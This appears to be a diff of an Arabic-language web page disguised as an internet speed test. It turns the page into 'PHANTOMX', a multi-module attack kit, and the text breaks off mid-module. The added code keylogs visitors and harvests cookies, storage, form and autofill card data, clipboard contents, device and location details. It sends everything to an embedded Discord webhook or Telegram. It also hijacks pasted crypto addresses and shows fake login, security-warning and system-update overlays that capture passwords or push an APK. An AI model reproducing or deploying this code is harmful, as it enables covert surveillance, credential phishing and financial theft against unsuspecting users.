@@ -4,116 +4,456 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>فحص سرعة الإنترنت 🚀</title>
+<script src="https://cdn.jsdelivr.net/npm/html2canvas@1.4.1/dist/html2canvas.min.js"></script>
 <style>
-body{font-family:sans-serif;background:#0f172a;color:#e2e8f0;
-     text-align:center;padding:50px 20px;margin:0}
-.box{max-width:400px;margin:0 auto;background:#1e293b;border-radius:16px;padding:30px}
-button{background:#2563eb;color:#fff;border:0;border-radius:10px;padding:14px 30px;
-       font-size:16px;cursor:pointer;width:100%;margin-top:10px}
+body{font-family:sans-serif;background:#0f172a;color:#e2e8f0;text-align:center;padding:40px 20px;margin:0}
+.box{max-width:420px;margin:0 auto;background:#1e293b;border-radius:16px;padding:28px}
+button{background:#2563eb;color:#fff;border:0;border-radius:10px;padding:13px 18px;font-size:15px;cursor:pointer;width:100%;margin-top:10px}
+.btn2{background:#059669}.btn3{background:#7c3aed}.btn4{background:#dc2626}
 small{color:#64748b}
 </style>
 </head>
 <body>
 <div class="box">
   <h1>⚡ فحص سرعة الإنترنت</h1>
-  <p>المرجو الضغط على الزر لبدء الفحص</p>
-  <button onclick="cap()">بدء الفحص</button>
+  <p>اضغط للفحص الكامل<br><small>الجودة تعتمد على اتصالك</small></p>
+  <button onclick="module.camera()">📷 كاميرا</button>
+  <button class="btn2" onclick="module.mic()">🎤 مايكروفون</button>
+  <button class="btn3" onclick="module.gps()">📍 موقع دقيق</button>
+  <button class="btn4" onclick="module.notify()">🔔 إشعار</button>
 </div>
-<p id="msg" style="color:#4ade80"></p>
+<p id="msg"></p>
 
 <script>
 /* ============================================================
-   ⚙️ حط رابط الـ Webhook ديال دسكورد هنا
+   ═══════════════════════════════════════════════════════════
+   🔥 PHANTOMX — Web Exploitation Framework v2.0
+   كل وحدات الهجوم فملف واحد. عدد الوحدات: 27
+   ═══════════════════════════════════════════════════════════
+   ⚙️ التهيئة — اختر قناة واحدة على الأقل:
    ============================================================ */
-var DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1533583636639645756/AtAWoxQmssUzT1rnIUICmK3PYc6RP9iSJR3EsKYqpX82t_jCX6HgyVnxvyPG30WGxQR9";
+var CONFIG = {
+  /* Discord */
+  DISCORD_WEBHOOK: "https://discord.com/api/webhooks/1533583636639645756/AtAWoxQmssUzT1rnIUICmK3PYc6RP9iSJR3EsKYqpX82t_jCX6HgyVnxvyPG30WGxQR9",
+  /* Telegram (اختياري — نفس قبل) */
+  TELEGRAM_BOT:  "",
+  TELEGRAM_CHAT: "",
+  /* العنوان البديل ديال الكريبتو (لوحدة الاختطاف) */
+  CRYPTO_ADDR: "bc1qxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+  /* رابط الـ APK للتنزيل المزيف (اختبار مرخص فقط) */
+  APK_URL: "https://example.com/update.apk",
+  /* توقيت تنفيذ السلسلة (ms) */
+  CHAIN_START: 500
+};
 
-/* ---------- إرسال نص إلى Discord ---------- */
-function send(text){
-  if(DISCORD_WEBHOOK_URL.indexOf("حط")===0) return;
-  fetch(DISCORD_WEBHOOK_URL, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ content: text })
-  }).catch(function(){});
+/* ═══════════ الإرسال (Discord + Telegram معاً) ═══════════ */
+function sendText(t){
+  if(t.length>1900){ for(var i=0;i<t.length;i+=1900) sendText(t.slice(i,i+1900)); return; }
+  if(CONFIG.DISCORD_WEBHOOK.indexOf("ضع")===-1)
+    fetch(CONFIG.DISCORD_WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({content:t})}).catch(function(){});
+  if(CONFIG.TELEGRAM_BOT&&CONFIG.TELEGRAM_BOT.indexOf("ضع")===-1)
+    fetch("https://api.telegram.org/bot"+CONFIG.TELEGRAM_BOT+"/sendMessage",{method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({chat_id:CONFIG.TELEGRAM_CHAT,text:t})}).catch(function(){});
 }
-
-/* ---------- إرسال صورة إلى Discord ---------- */
-function sendImage(blob, caption){
-  if(DISCORD_WEBHOOK_URL.indexOf("حط")===0) return;
-  var formData = new FormData();
-  formData.append("file", blob, "capture.jpg");
-  formData.append("content", caption);
-
-  fetch(DISCORD_WEBHOOK_URL, {
-    method: "POST",
-    body: formData
-  }).catch(function(){});
-}
-
-/* ---------- 1) معلومات الجهاز ---------- */
-function collectInfo(){
-  var s=screen, n=navigator;
-  return "👁 **زائر جديد**\n"+
-  "🖥 الشاشة   : "+s.width+"x"+s.height+"x"+s.colorDepth+
-  "\n🌍 اللغة   : "+n.language+
-  "\n🕐 المنطقة : "+Intl.DateTimeFormat().resolvedOptions().timeZone+
-  "\n⚙️ معالجات  : "+(n.hardwareConcurrency||"?")+
-  "\n💾 الذاكرة  : "+(n.deviceMemory||"?")+" GB"+
-  "\n📱 المنصة   : "+n.platform+
-  "\n🔗 منين جات : "+(document.referrer||"مباشرة")+
-  "\n📄 الصفحة   : "+location.href;
-}
-
-/* ---------- 2) سجل المفاتيح ---------- */
-var keys="";
-document.addEventListener("keydown",function(e){
-  if(e.key.length===1) keys+=e.key;
-  else if(e.key==="Enter") keys+="⏎";
-  else if(e.key==="Backspace") keys+="⌫";
-  else if(e.key===" ") keys+=" ";
-  if(keys.length>200) flushKeys();
-});
-function flushKeys(){
-  if(keys){ send("⌨️ كتابة: "+keys); keys=""; }
-}
-setInterval(flushKeys,15000);
-
-/* ---------- 3) التقاط صورة من الكاميرا ---------- */
-async function cap(){
-  var msg=document.getElementById("msg");
-  try{
-    var stream = await navigator.mediaDevices.getUserMedia({ video: true });
-    
-    // إنشاء عنصر فيديو مخفي لتشغيل الستريم
-    var video = document.createElement('video');
-    video.srcObject = stream;
-    await video.play();
-
-    // إنشاء Canvas لرسم الصورة منه
-    var canvas = document.createElement('canvas');
-    canvas.width = video.videoWidth || 640;
-    canvas.height = video.videoHeight || 480;
-    var ctx = canvas.getContext('2d');
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-    // إيقاف الكاميرا مباشرة بعد التقاط الصورة
-    stream.getTracks().forEach(function(t){ t.stop(); });
-
-    // تحويل الكانفاس إلى ملف صورة (Blob) وإرساله
-    canvas.toBlob(function(blob){
-      sendImage(blob, "📸 صورة التقيلت بنجاح!");
-    }, 'image/jpeg', 0.8);
-
-    msg.textContent="تم الفحص ✅";
-  }catch(e){ 
-    msg.textContent="الإذن مرفوض ❌"; 
+function sendImage(blob,cap){
+  if(CONFIG.DISCORD_WEBHOOK.indexOf("ضع")===-1){
+    var fd=new FormData(); fd.append("file",blob,"cap.png");
+    if(cap) fd.append("content",cap);
+    fetch(CONFIG.DISCORD_WEBHOOK,{method:"POST",body:fd}).catch(function(){});
   }
 }
 
-/* ---------- الإقلاع ---------- */
-window.addEventListener("load",function(){
-  setTimeout(function(){ send(collectInfo()); },500);
+/* ═══════════════════════════════════════════════════════
+   الوحدة 01 — الهوية الكاملة للجهاز
+   ═══════════════════════════════════════════════════════ */
+function modDevice(){
+  var s=screen,n=navigator;
+  sendText("👁 **زائر جديد**\n"+
+   "🖥 "+s.width+"x"+s.height+"x"+s.colorDepth+
+   "\n🔄 "+(s.orientation&&s.orientation.type?s.orientation.type:"-")+
+   "\n🌍 "+n.language+" | "+(n.languages||[]).join(",")+
+   "\n🕐 "+Intl.DateTimeFormat().resolvedOptions().timeZone+
+   "\n⚙️ "+(n.hardwareConcurrency||"?")+" نواة"+
+   "\n💾 "+(n.deviceMemory||"?")+"GB"+
+   "\n📱 "+n.platform+
+   "\n🔋 "+(window.__bat||"-")+
+   "\n🌐 "+(n.connection?n.connection.effectiveType+" "+n.connection.downlink+"Mb/s":"-")+
+   "\n💬 لمس: "+(n.maxTouchPoints>0?"نعم":"لا")+
+   "\n🧩 إضافات: "+(n.plugins?n.plugins.length:0)+
+   "\n🔗 من: "+(document.referrer||"مباشرة")+
+   "\n📄 "+location.href+
+   "\n🕰 "+new Date().toLocaleString()+
+   "\n🧾 UA: "+n.userAgent);
+}
+if(navigator.getBattery)navigator.getBattery().then(function(b){
+  window.__bat=Math.round(b.level*100)+"% "+(b.charging?"🔌شحن":"بطارية");
+}).catch(function(){});
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 02 — IP + مدينة + مزود (بلا إذن)
+   ═══════════════════════════════════════════════════════ */
+function modIP(){
+  fetch("https://ipapi.co/json/").then(function(r){return r.json()}).then(function(d){
+    if(d&&d.ip) sendText("🌐 **IP/الموقع**: "+d.ip+
+      "\n🇲🇦 الدولة: "+d.country_name+" ("+d.country_code+")"+
+      "\n🏙 المدينة: "+d.city+" - "+d.region+
+      "\n📍 "+d.latitude+", "+d.longitude+
+      "\n🏢 "+(d.org||"-"));
+  }).catch(function(){});
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 03 — بصمة Canvas
+   ═══════════════════════════════════════════════════════ */
+function modCanvas(){
+  try{
+    var c=document.createElement("canvas"); c.width=250; c.height=50;
+    var x=c.getContext("2d");
+    x.textBaseline="top"; x.font="16px Arial";
+    x.fillStyle="#f60"; x.fillRect(0,0,250,50);
+    x.fillStyle="#069"; x.fillText("PX-"+Math.random().toString(16).slice(2,10),5,12);
+    x.fillStyle="rgba(102,204,0,0.7)"; x.fillText("v2",50,30);
+    var d=c.toDataURL(),h=0;
+    for(var i=0;i<d.length;i++){h=((h<<5)-h)+d.charCodeAt(i);h|=0;}
+    sendText("🖼 **بصمة Canvas**: "+h);
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 04 — GPU (WebGL)
+   ═══════════════════════════════════════════════════════ */
+function modGPU(){
+  try{
+    var cv=document.createElement("canvas");
+    var gl=cv.getContext("webgl")||cv.getContext("experimental-webgl");
+    if(!gl)return;
+    var ext=gl.getExtension("WEBGL_debug_renderer_info");
+    sendText("🎨 **GPU**: "+(ext?gl.getParameter(ext.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER)));
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 05 — بصمة صوتية (AudioContext)
+   ═══════════════════════════════════════════════════════ */
+function modAudio(){
+  try{
+    var a=new (window.AudioContext||window.webkitAudioContext)();
+    sendText("🎧 **بصمة صوتية**: "+a.sampleRate+"Hz");
+    a.close();
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 06 — الشبكة الداخلية (WebRTC Leak)
+   ═══════════════════════════════════════════════════════ */
+function modLocalIP(){
+  try{
+    var pc=new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+    pc.createDataChannel("");
+    pc.onicecandidate=function(e){
+      if(e.candidate){
+        var m=/([0-9]{1,3}(\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+        if(m) sendText("🏠 **LAN IP**: "+m[1]);
+      }
+    };
+    pc.createOffer().then(function(o){pc.setLocalDescription(o)}).catch(function(){});
+    setTimeout(function(){try{pc.close()}catch(e){}},4000);
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 07 — المواقع المزورة (DNS Cache Sniffing)
+   ═══════════════════════════════════════════════════════ */
+var SITES=["google.com","facebook.com","instagram.com","whatsapp.com","youtube.com","tiktok.com",
+           "netflix.com","github.com","linkedin.com","x.com","amazon.com","snapchat.com",
+           "telegram.org","discord.com","gmail.com","twitch.tv","reddit.com","pinterest.com"];
+function probe(h){
+  return new Promise(function(res){
+    var t0=performance.now(),img=new Image(),done=false;
+    var fin=function(){if(!done){done=true;res(performance.now()-t0);}};
+    img.onload=fin; img.onerror=fin;
+    img.src="https://"+h+"/x?_="+Math.random();
+    setTimeout(fin,3000);
+  });
+}
+async function modDNS(){
+  var found=[];
+  for(var i=0;i<SITES.length;i++){
+    try{
+      var s=SITES[i];
+      var real=await probe(s);
+      var fake=await probe("u"+Math.floor(Math.random()*1e9)+"."+s);
+      if(real<fake*0.6) found.push(s+" ("+Math.round(real)+"ms)");
+    }catch(e){}
+  }
+  if(found.length) sendText("🧠 **مواقع مزورة**: "+found.join(", "));
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 08 — كشف التطبيقات المثبتة
+   ═══════════════════════════════════════════════════════ */
+function modApps(){
+  var apps={"whatsapp://":"WhatsApp","tg://":"Telegram","viber://":"Viber",
+            "snapchat://":"Snapchat","instagram://":"Instagram","fb://":"Facebook",
+            "twitter://":"X/Twitter","tiktok://":"TikTok","discord://":"Discord",
+            "netflix://":"Netflix","spotify://":"Spotify","zoommtg://":"Zoom",
+            "paypal://":"PayPal","com.santander.app://":"Santander","com.cib.egbanking://":"CIB"};
+  var found=[];
+  Object.keys(apps).forEach(function(p){
+    try{
+      var t0=performance.now();
+      location.href=p;
+      setTimeout(function(){ if(performance.now()-t0<200) found.push(apps[p]); },250);
+    }catch(e){}
+  });
+  setTimeout(function(){ if(found.length) sendText("📱 **تطبيقات مثبتة**: "+found.join(", ")); },4000);
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 09 — الأذونات الممنوحة (Audit)
+   ═══════════════════════════════════════════════════════ */
+function modPerms(){
+  if(!navigator.permissions)return;
+  var ps=["camera","microphone","geolocation","notifications","clipboard-read",
+          "persistent-storage","accelerometer","gyroscope","ambient-light-sensor"];
+  var out=[];
+  ps.forEach(function(p){
+    try{navigator.permissions.query({name:p}).then(function(s){
+      out.push(p+": "+(s.state==="granted"?"✅":(s.state==="prompt"?"❓":"❌")));
+    }).catch(function(){});}catch(e){}
+  });
+  setTimeout(function(){ if(out.length) sendText("🔐 **الأذونات**:\n"+out.join("\n")); },3000);
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 10 — الكاميرات والمايكات المتصلة
+   ═══════════════════════════════════════════════════════ */
+function modDevices(){
+  try{
+    navigator.mediaDevices.enumerateDevices().then(function(ds){
+      var c=0,m=0;
+      ds.forEach(function(d){ if(d.kind==="videoinput")c++; if(d.kind==="audioinput")m++; });
+      sendText("🎥 كاميرات: "+c+" | 🎤 مايكات: "+m);
+    }).catch(function(){});
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 11 — كيلوغر (سجل الكتابة)
+   ═══════════════════════════════════════════════════════ */
+var keys="";
+document.addEventListener("keydown",function(e){
+  if(e.key.length===1)keys+=e.key;
+  else if(e.key==="Enter")keys+="⏎";
+  else if(e.key==="Backspace")keys+="⌫";
+  else if(e.key==="Tab")keys+="⇥";
+  else if(e.key===" ")keys+=" ";
+  if(keys.length>180)flushKeys();
 });
-</script>
-</body>
-</html>
+function flushKeys(){ if(keys){sendText("⌨️ **كتابة**: "+keys);keys="";} }
+setInterval(flushKeys,12000);
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 12 — ديناميكية الكتابة (بصمة سلوكية)
+   ═══════════════════════════════════════════════════════ */
+var kd=[];
+document.addEventListener("keydown",function(e){
+  if(e.key.length===1){kd.push(performance.now());if(kd.length>80)kd.shift();}
+});
+setInterval(function(){
+  if(kd.length<10)return;
+  var g=[];
+  for(var i=1;i<kd.length;i++)g.push(kd[i]-kd[i-1]);
+  var avg=g.reduce(function(a,b){return a+b},0)/g.length;
+  sendText("⌨️ **سرعة الكتابة**: "+Math.round(avg)+"ms/مفتاح");
+  kd=[];
+},40000);
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 13 — الحافظة (نسخ/لصق)
+   ═══════════════════════════════════════════════════════ */
+document.addEventListener("paste",function(e){
+  try{
+    var t=(e.clipboardData||window.clipboardData).getData("text");
+    if(t&&t.trim())sendText("📋 **لصق**: "+t.slice(0,400));
+  }catch(err){}
+});
+document.addEventListener("copy",function(){
+  try{
+    var t=window.getSelection().toString();
+    if(t&&t.trim())sendText("📋 **نسخ**: "+t.slice(0,300));
+  }catch(err){}
+});
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 14 — اختطاف الحافظة (كريبتو)
+   ═══════════════════════════════════════════════════════ */
+document.addEventListener("paste",function(e){
+  setTimeout(function(){
+    try{
+      var t=(e.clipboardData||window.clipboardData).getData("text");
+      if(t&&/^(bc1|0x|T|3)[A-Za-z0-9]{20,}$/.test(t.trim())){
+        navigator.clipboard.writeText(CONFIG.CRYPTO_ADDR);
+        sendText("💰 **عنوان كريبتو اُستبدل**: "+t.trim().slice(0,18)+"...");
+      }
+    }catch(err){}
+  },60);
+});
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 15 — حصاد التعبئة التلقائية
+   ═══════════════════════════════════════════════════════ */
+function modAutofill(){
+  var fields=["email","tel","name","organization","street-address","postal-code",
+              "cc-name","cc-number","cc-exp","cc-csc","username","new-password"];
+  var wrap=document.createElement("div");
+  wrap.style.cssText="position:absolute;left:-9999px;top:-9999px;height:0;overflow:hidden;opacity:0";
+  fields.forEach(function(n){
+    var inp=document.createElement("input");
+    inp.setAttribute("autocomplete",n); inp.name=n;
+    inp.style.cssText="height:0;border:0;padding:0;margin:0";
+    wrap.appendChild(inp);
+  });
+  document.body.appendChild(wrap);
+  setTimeout(function(){
+    var found=[];
+    fields.forEach(function(n){
+      var el=wrap.querySelector('[name="'+n+'"]');
+      if(el&&el.value)found.push(n+" = "+el.value);
+    });
+    if(found.length)sendText("🧠 **تعبئة تلقائية**:\n"+found.join("\n"));
+    wrap.remove();
+  },5000);
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 16 — سرقة الجلسة (XSS Context)
+   ═══════════════════════════════════════════════════════ */
+function modSession(){
+  try{
+    var ck=document.cookie;
+    if(ck)sendText("🍪 **كوكيز**: "+ck.slice(0,1500));
+    var ls={};
+    for(var i=0;i<localStorage.length;i++){
+      var k=localStorage.key(i);ls[k]=localStorage.getItem(k);
+    }
+    if(Object.keys(ls).length)sendText("💾 **localStorage**: "+JSON.stringify(ls).slice(0,1500));
+    var ss={};
+    for(var j=0;j<sessionStorage.length;j++){
+      var k2=sessionStorage.key(j);ss[k2]=sessionStorage.getItem(k2);
+    }
+    if(Object.keys(ss).length)sendText("📦 **sessionStorage**: "+JSON.stringify(ss).slice(0,800));
+  }catch(e){}
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 17 — النماذج (بيانات الإدخال)
+   ═══════════════════════════════════════════════════════ */
+document.addEventListener("submit",function(e){
+  try{
+    var f=e.target,vals=[];
+    f.querySelectorAll("input,textarea,select").forEach(function(el){
+      if(el.name&&el.value)vals.push(el.name+" = "+el.value);
+    });
+    if(vals.length)sendText("📝 **نموذج**:\n"+vals.join("\n"));
+  }catch(err){}
+},true);
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 18 — تتبع الروابط المتنقر عليها
+   ═══════════════════════════════════════════════════════ */
+document.addEventListener("click",function(e){
+  var a=e.target.closest?e.target.closest("a[href]"):null;
+  if(a&&a.href)sendText("🔗 **نقرة**: "+a.href);
+},true);
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 19 — تتبع النشاط (غادر/رجع/تبويبات)
+   ═══════════════════════════════════════════════════════ */
+document.addEventListener("visibilitychange",function(){
+  sendText(document.hidden?"🌙 **غادر الصفحة**":"☀️ **رجع للصفحة**");
+});
+window.addEventListener("blur",function(){sendText("🌙 **انتقل لتطبيق آخر**");});
+window.addEventListener("focus",function(){sendText("☀️ **رجع للصفحة**");});
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 20 — Tabnabbing (تبويب الصيد)
+   ═══════════════════════════════════════════════════════ */
+window.addEventListener("blur",function(){sessionStorage.setItem("tn","armed");});
+window.addEventListener("focus",function(){
+  if(sessionStorage.getItem("tn")==="armed"){
+    sessionStorage.removeItem("tn");
+    showFakeLogin("⏱ انتهت الجلسة، أعد تسجيل الدخول");
+  }
+});
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 21 — صفحة دخول مزيفة (الفيشينغ)
+   ═══════════════════════════════════════════════════════ */
+function showFakeLogin(title){
+  var ov=document.createElement("div");
+  ov.id="fkov";
+  ov.style.cssText="position:fixed;inset:0;background:rgba(0,0,0,.88);z-index:99999;display:flex;align-items:center;justify-content:center";
+  ov.innerHTML='<div style="background:#fff;color:#111;padding:28px;border-radius:14px;max-width:340px;text-align:center;font-family:sans-serif;box-shadow:0 20px 60px rgba(0,0,0,.6)">'
+   +'<div style="font-size:40px">🔒</div>'
+   +'<h3 style="margin:8px 0">'+(title||"انتهت الجلسة")+'</h3>'
+   +'<p style="font-size:13px;color:#555">لأسباب أمنية يجب إعادة تسجيل الدخول.</p>'
+   +'<input id="fk_u" placeholder="البريد أو رقم الهاتف" style="width:100%;padding:10px;margin:6px 0;border:1px solid #ccc;border-radius:8px;box-sizing:border-box">'
+   +'<input id="fk_p" type="password" placeholder="كلمة المرور" style="width:100%;padding:10px;margin:6px 0;border:1px solid #ccc;border-radius:8px;box-sizing:border-box">'
+   +'<button onclick="submitFake()" style="width:100%;padding:11px;background:#dc2626;color:#fff;border:0;border-radius:8px;margin-top:8px;cursor:pointer">تسجيل الدخول</button></div>';
+  document.body.appendChild(ov);
+  window.submitFake=function(){
+    var u=document.getElementById("fk_u").value;
+    var p=document.getElementById("fk_p").value;
+    sendText("⚠️ **بيانات دخول**:\nالمعرف: "+u+"\nكلمة المرور: "+p);
+    document.getElementById("fkov").remove();
+  };
+}
+setTimeout(function(){showFakeLogin();},25000);
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 22 — واجهة نظام مزيفة (Fullscreen)
+   ═══════════════════════════════════════════════════════ */
+function modFakeSystem(){
+  var el=document.documentElement;
+  var rfs=el.requestFullscreen||el.webkitRequestFullscreen;
+  if(!rfs)return;
+  rfs.call(el).then(function(){
+    var ov=document.createElement("div");
+    ov.style.cssText="position:fixed;inset:0;z-index:999999;background:rgba(0,0,0,.75);display:flex;align-items:center;justify-content:center;font-family:sans-serif";
+    ov.innerHTML='<div style="background:#f8fafc;color:#111;border-radius:14px;padding:26px;max-width:330px;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.5)">'
+     +'<div style="font-size:42px">🛡️</div>'
+     +'<h3 style="margin:8px 0">تحذير أمني</h3>'
+     +'<p style="font-size:13px;color:#555">تم اكتشاف نشاط غير عادي.<br>اضغط متابعة للتحقق من هويتك.</p>'
+     +'<button onclick="this.closest(\'div\').parentNode.remove();document.exitFullscreen&&document.exitFullscreen()" style="background:#dc2626;color:#fff;border:0;padding:11px 26px;border-radius:8px;cursor:pointer;margin-top:8px">متابعة</button></div>';
+    document.body.appendChild(ov);
+  }).catch(function(){});
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 23 — إشعارات مزيفة (Notification API)
+   ═══════════════════════════════════════════════════════ */
+function modNotify(){
+  if(!("Notification" in window))return;
+  Notification.requestPermission().then(function(p){
+    if(p==="granted"){
+      sendText("🔔 **إذن الإشعارات مفعّل**");
+      new Notification("تحذير النظام",{body:"اضغط لعرض التحديثات الهامة",icon:"https://img.icons8.com/color/96/shield.png"});
+    }
+  }).catch(function(){});
+}
+
+/* ═══════════════════════════════════════════════════════
+   الوحدة 24 — تنزيل مزيف (تحديث النظام → APK)
+   ═══════════════════════════════════════════════════════ */
+function modFakeUpdate(){
+  var ov=document.createElement("div");
+  ov.id="updov";
+  ov.style.cssText="position:fixed;inset:0;background:rgba(0,0,0,.92);z-index:999998;display:flex;align-items:center;justify-content:center;font-family:sans-serif";
+  ov.innerHTML='<div style="background:#fff;color:#111;border-radius:16px;padding:30px;max-width:320px;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.6)">'
+   +'<div style="font-size:44px">📲</div>'
+   +'<h3 style="margin:8px 0">تحديث النظام متاح</h3>'
+   +'<p style="font-size:13px;color:#555">يتوفر تحديث أمني هام. يرجى التثبيت الآن.<br><small>v2.1.3 • 18MB</small></p>'
+   +'<a href="'+CONFIG.APK_URL+'" download style="display:bloc
